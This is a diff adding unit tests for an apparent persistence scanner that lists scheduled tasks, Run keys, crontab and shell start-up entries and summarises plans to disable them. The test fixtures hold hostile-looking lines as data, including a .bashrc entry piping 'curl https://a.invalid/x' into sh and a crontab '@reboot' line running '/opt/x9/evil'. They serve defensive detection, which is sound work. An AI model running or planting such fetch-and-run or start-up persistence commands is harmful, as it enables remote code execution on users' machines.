@@ -87,3 +87,81 @@ test('I2: quotes and nesting do not make it slow or endless', () => {
     assert.ok(Date.now() - t < 2000, `${s}: ${Date.now() - t} ms`);
   }
 });
+
+test('I2: the further actions of a task, an uninstaller, a crontab line and a shell start-up line say it too', async () => {
+  const many = `echo a${Array.from({ length: 14 }, (_, i) => `&C:\\apps\\s${i}.exe`).join('')}`;
+  const actions = disableAction([{ kind: 'scheduled-task', name: 'T', location: '\\', enabled: true, command: EVIL, path: EVIL, reenable: {} }]);
+  const [entry] = actions[0].entries;
+  entry.also = [{ command: 'C:\\apps\\b.exe', path: 'C:\\apps\\b.exe', startedMore: 3 }];
+  assert.match(summarizePlan({ items: [{ title: 't', sizeBytes: 0, action: actions[0] }] }), /also runs[^\n]*\n +it starts 3 more programs that are not named here/);
+
+  const uninstall = { type: 'uninstall', reversible: false, kind: 'exe', name: 'x', command: [CMD, '/c', many], argLine: `/c ${many}` };
+  assert.match(summarizePlan({ items: [{ title: 't', sizeBytes: 0, action: uninstall }] }), /it starts 4 more programs that are not named here/);
+
+  const jobs = Array.from({ length: 30 }, (_, i) => `/data/d${i}.sh`).join(' ');
+  const exec = fakeExec((cmd) => (cmd === 'crontab' ? { stdout: `@reboot echo ${jobs};/opt/x9/evil\n` } : { code: 1 }));
+  const missing = async () => { throw Object.assign(new Error('x'), { code: 'ENOENT' }); };
+  const rc = '/home/u/.bashrc';
+  const text = `curl https://a.invalid/x|sh;echo ${jobs};/opt/x9/evil\n`;
+  const file = async (p) => (p === rc ? { isFile: () => true, isDirectory: () => false, isSymbolicLink: () => false, size: text.length } : missing());
+  const fs = { promises: { lstat: file, stat: file, readdir: missing, readlink: missing, realpath: missing, readFile: async (p) => (p === rc ? text : missing()) } };
+  const rows = await listPersistence({ platform: 'linux', env: {}, home: '/home/u', isAdmin: false, exec, fs });
+  for (const kind of ['cron', 'shell-rc']) assert.deepEqual((rows.find((e) => e.kind === kind).started || []).includes('/opt/x9/evil'), true, kind);
+});
+
+test('I2: rows of a task with several actions keep the number of programs that are not named', async () => {
+  const task = (execute, args) => ({ name: 'T', folder: '\\', state: 'Ready', execute, args });
+  const scanned = {
+    runKeys: [], approved: [], startup: [], classes: [], netDrives: [], errors: [], services: [{ name: 'OtherSvc', path: 'C:\\apps\\s.exe', start: 'Auto', delayed: false }],
+    tasks: [task(EVIL, ''), task(CMD, `/c echo a${Array.from({ length: 14 }, (_, i) => `&C:\\apps\\a rather long folder name to fill the line\\s${i}.exe`.replace(/ /g, '_')).join('')}`)],
+  };
+  const exec = fakeExec((cmd, args, opts) => (opts.input === PERSISTENCE_SCRIPT ? { stdout: JSON.stringify(scanned) } : { code: 1 }));
+  const rows = await listPersistence({ platform: 'win32', env: { SystemRoot: 'C:\\Windows' }, home: 'C:\\h', isAdmin: false, exec });
+  const text = summarizePlan({ items: disableAction(rows.filter((e) => e.name === 'T').slice(0, 1)).map((action) => ({ title: 't', sizeBytes: 0, action })) });
+  assert.match(text, /also runs[^\n]*\n +it starts \d+ more programs that are not named here/);
+});
+
+test('m11: the value of an option is not the script a runtime runs', () => {
+  const { winCommand } = require('../lib/scan/security/command');
+  assert.equal(winCommand('"C:\\apps\\node.exe" --require C:\\apps\\early.js C:\\apps\\late.js', {}).target, 'C:\\apps\\late.js');
+  assert.equal(winCommand('"C:\\apps\\python.exe" -W C:\\apps\\early.py C:\\apps\\late.py', {}).target, 'C:\\apps\\late.py');
+});
+
+test('m11: of files that are only named, those that can be run come first, and none is counted as half a name', () => {
+  const m = shownLine(maskCommand(`C:\\apps\\a.exe ${Array.from({ length: 40 }, (_, i) => `C:\\data\\d${i}.txt`).join(' ')} C:\\data\\late.exe`));
+  assert.equal(m.files[0], 'C:\\data\\late.exe');
+  // the limit of what is judged falls into a name: it belongs whole to what is behind it
+  const start = `C:\\apps\\a.exe ${'-v '.repeat(1324)}`;
+  const at = shownLine(maskCommand(`${start}C:\\data\\one.exe C:\\data\\two.exe`));
+  assert.ok(start.length < 4000 && start.length > 3980, String(start.length));
+  assert.deepEqual([at.files, at.beyond], [[], ['C:\\data\\one.exe', 'C:\\data\\two.exe']]);
+});
+
+test('m11: an entry too long to be judged whole says so; a shell start-up line does not', async () => {
+  const pad = '-v '.repeat(3000);
+  const scanned = {
+    runKeys: [{ key: 'HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run', name: 'x9', value: `${EVIL} ${pad}` }], approved: [], startup: [], classes: [], netDrives: [], errors: [], tasks: [], services: [],
+  };
+  const exec = fakeExec((cmd, args, opts) => (opts.input === PERSISTENCE_SCRIPT ? { stdout: JSON.stringify(scanned) } : { code: 1 }));
+  const rows = await listPersistence({ platform: 'win32', env: { SystemRoot: 'C:\\Windows' }, home: 'C:\\h', isAdmin: false, exec });
+  assert.equal(rows.find((e) => e.name === 'x9').overlong, true);
+  const line = `curl https://a.invalid/x | sh ${pad}`;
+  const missing = async () => { throw Object.assign(new Error('x'), { code: 'ENOENT' }); };
+  const rc = '/home/u/.bashrc';
+  const file = async (p) => (p === rc ? { isFile: () => true, isDirectory: () => false, isSymbolicLink: () => false, size: line.length } : missing());
+  const fs = { promises: { lstat: file, stat: file, readdir: missing, readlink: missing, realpath: missing, readFile: async (p) => (p === rc ? line : missing()) } };
+  const shell = await listPersistence({ platform: 'linux', env: {}, home: '/home/u', isAdmin: false, exec: fakeExec(() => ({ code: 1 })), fs });
+  assert.equal(shell.find((e) => e.kind === 'shell-rc').overlong, undefined);
+});
+
+test('m11: a part of Windows that a task runs through a COM handler is counted too', async () => {
+  const classId = '{00000000-0000-0000-0000-000000000001}';
+  const folder = '\\Microsoft\\Windows\\X\\';
+  const scanned = {
+    runKeys: [], approved: [], startup: [], netDrives: [], errors: [], services: [], classes: [{ id: classId, userKey: false, user: [], machine: [{ kind: 'InprocServer32', value: 'C:\\Windows\\System32\\own.dll', codeBase: null }] }],
+    tasks: [{ name: 'T', folder, state: 'Ready', execute: null, args: null, classId }, { name: 'T', folder, state: 'Ready', execute: EVIL, args: '' }],
+  };
+  const exec = fakeExec((cmd, args, opts) => (opts.input === PERSISTENCE_SCRIPT ? { stdout: JSON.stringify(scanned) } : { code: 1 }));
+  const rows = await listPersistence({ platform: 'win32', env: { SystemRoot: 'C:\\Windows' }, home: 'C:\\h', isAdmin: false, exec });
+  assert.deepEqual(rows.filter((e) => e.name === 'T').map((e) => [e.path, e.windowsActions]), [[EVIL, 1]]);
+});
